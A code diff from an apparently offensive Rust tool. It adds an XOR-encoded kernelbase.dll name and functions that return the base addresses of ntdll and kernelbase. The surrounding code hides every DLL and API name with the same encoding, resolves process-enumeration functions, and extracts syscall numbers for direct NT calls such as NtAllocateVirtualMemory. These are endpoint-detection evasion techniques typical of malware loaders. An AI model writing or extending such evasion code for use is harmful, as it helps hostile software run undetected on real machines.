@@ -47,6 +47,7 @@ unsafe fn resolve<T>(dll_enc: &[u8], name_enc: &[u8]) -> Option<T> {
 
 const K32:  &[u8] = &[0x31,0x3F,0x28,0x34,0x3F,0x36,0x69,0x68,0x74,0x3E,0x36,0x36]; // kernel32.dll
 const NTDLL: &[u8] = &[0x34,0x2E,0x3E,0x36,0x36,0x74,0x3E,0x36,0x36];               // ntdll.dll
+const KB:   &[u8] = &[0x31,0x3F,0x28,0x34,0x3F,0x36,0x38,0x3B,0x29,0x3F,0x74,0x3E,0x36,0x36]; // kernelbase.dll
 
 // NT function names — used by syscall.rs to resolve stubs and extract SSNs.
 pub const N_NT_ALLOC:   &[u8] = &[0x14,0x2E,0x1B,0x36,0x36,0x35,0x39,0x3B,0x2E,0x3F,0x0C,0x33,0x28,0x2E,0x2F,0x3B,0x36,0x17,0x3F,0x37,0x35,0x28,0x23]; // NtAllocateVirtualMemory
@@ -85,6 +86,20 @@ pub unsafe fn toolhelp32_snapshot()     -> Option<FnSnapshot>             { reso
 pub unsafe fn process32_first()         -> Option<FnProcess32First>       { resolve(K32, N_PROCESS32_FIRST) }
 pub unsafe fn process32_next()          -> Option<FnProcess32Next>        { resolve(K32, N_PROCESS32_NEXT) }
 pub unsafe fn sleep()                   -> Option<FnSleep>                { resolve(K32, N_SLEEP) }
+
+/// Return the base address of ntdll (the HMODULE value from LoadLibraryA).
+pub unsafe fn ntdll_base() -> Option<*const u8> {
+    let dll = decode(NTDLL);
+    let hmod = LoadLibraryA(PCSTR(dll.as_ptr())).ok()?;
+    Some(hmod.0 as *const u8)
+}
+
+/// Return the base address of kernelbase.dll.
+pub unsafe fn kernelbase_base() -> Option<*const u8> {
+    let dll = decode(KB);
+    let hmod = LoadLibraryA(PCSTR(dll.as_ptr())).ok()?;
+    Some(hmod.0 as *const u8)
+}
 
 /// Return the raw address of an ntdll export for SSN parsing — no type cast.
 pub unsafe fn nt_raw(name_enc: &[u8]) -> Option<*const std::ffi::c_void> {
